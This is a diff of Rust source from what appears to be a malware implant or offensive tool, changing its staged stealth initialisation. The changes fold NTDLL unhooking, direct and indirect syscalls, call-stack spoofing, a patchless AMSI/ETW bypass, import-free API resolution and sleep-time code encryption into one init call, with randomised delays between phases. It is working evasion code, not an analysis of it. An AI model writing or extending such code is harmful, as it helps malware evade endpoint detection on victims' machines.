@@ -276,34 +276,24 @@ async fn staged_stealth_init() {
     let _ = std::env::var("PROCESSOR_ARCHITECTURE");
     sleep(Duration::from_millis(rng.gen_range(300..1000))).await;
     
-    // NTDLL unhooking first
-    if crate::native::init() {
-        info!("    Phase 5a: NTDLL unhooking  EDR hooks removed");
+    // Initialize ALL native stealth modules in correct order:
+    // 1. NTDLL unhooking (remove EDR hooks)
+    // 2. Direct syscalls (SSN resolution)
+    // 3. GhostStack (call stack spoofing)
+    // 4. HWBP bypass (patchless AMSI/ETW)
+    // 5. PEB Resolver (import-free API resolution)
+    // 6. Foliage sleep (.text encryption during sleep)
+    if crate::native::init_all() {
+        info!("    Phase 5a: All native stealth modules initialized");
     } else {
-        warn!("    Phase 5a: NTDLL unhooking failed (continuing)");
-    }
-    
-    sleep(Duration::from_secs(rng.gen_range(10..30))).await;
-    
-    // Direct syscalls
-    let direct_count = crate::native::direct_syscall::init();
-    let use_direct = direct_count > 0;
-    
-    if use_direct {
-        info!("    Phase 5b: {} direct syscalls resolved", direct_count);
-    } else {
-        warn!("    Phase 5b: Direct syscalls failed, trying indirect...");
+        warn!("    Phase 5a: Native init partial failure (continuing)");
     }
     
     sleep(Duration::from_secs(rng.gen_range(5..15))).await;
     
     // Indirect syscalls as backup
     if indirect_syscall::init() {
-        if use_direct {
-            info!("    Phase 5c: Indirect syscalls ready (backup)");
-        } else {
-            info!("    Phase 5c: Indirect syscalls ready (primary)");
-        }
+        info!("    Phase 5b: Indirect syscalls ready (backup)");
     }
     
     // 
